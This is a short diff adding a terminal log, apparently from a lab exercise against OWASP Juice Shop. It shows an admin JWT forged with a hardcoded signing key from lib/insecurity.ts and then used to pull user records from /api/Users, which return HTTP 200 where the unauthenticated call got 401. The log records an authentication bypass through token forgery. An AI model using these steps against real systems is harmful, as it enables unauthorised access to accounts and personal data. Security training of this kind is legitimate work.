@@ -1,0 +1,7 @@
+$ curl -s -o /dev/null -w "%{http_code}" $URL/api/Users        # без токена
+401
+$ node forge.js   # підпис токена {id:1, role:"admin"} вшитим ключем з lib/insecurity.ts
+eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6I...
+$ curl -s $URL/api/Users -H "Authorization: Bearer $FORGED" | head -c 160
+{"status":"success","data":[{"id":1,"username":"","email":"admin@juice-sh.op","role":"admin","deluxeToken":"","lastLoginIp":"","profileImage":"assets/public/ima...
+[HTTP 200]
